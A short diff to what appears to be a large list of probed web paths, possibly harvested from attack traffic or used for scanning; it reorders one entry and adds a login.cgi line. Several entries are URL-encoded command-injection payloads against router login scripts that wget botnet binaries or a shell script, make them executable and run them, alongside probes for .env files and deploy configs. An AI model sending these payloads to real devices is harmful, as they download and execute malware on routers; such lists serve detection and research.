@@ -498,6 +498,7 @@ wsman
 .env_old
 @vite/client
 HNAP1/
+ReportServer
 abc6
 abc8
 backups/.env
@@ -514,7 +515,6 @@ xmlrpc.php
 .github/workflows/deploy.yml
 Dockerfile
 RDWeb/Pages
-ReportServer
 abc7
 adminer.php
 app.js
@@ -11296,6 +11296,7 @@ log/app.log?v=18e6211e01dbad22
 log/development%2elog
 logging/%2eenv
 login.cgi?cli=aa%20aa%27;cd%20/tmp;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.mips%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.mpsl%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.arm7%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%26%26exit;wget%20-q%20http://127.0.0.1/a3f8d2/kaizen.arm%20-O%20.k%26%26chmod%20777%20.k%26%26./.k%20selfrep.dlink%27$
+login.cgi?cli=aa%20aa%27;wget%20http://127.0.0.1:43963/xoew.sh%20-O%20-%3E%20/tmp/kh;sh%20/tmp/kh%27$
 login.cgi?cli=aa%20aa%27;wget%20http://127.0.0.1:43963/xoew.sh%20-O-%20%7Csh%27
 login/
 login/%252eenv
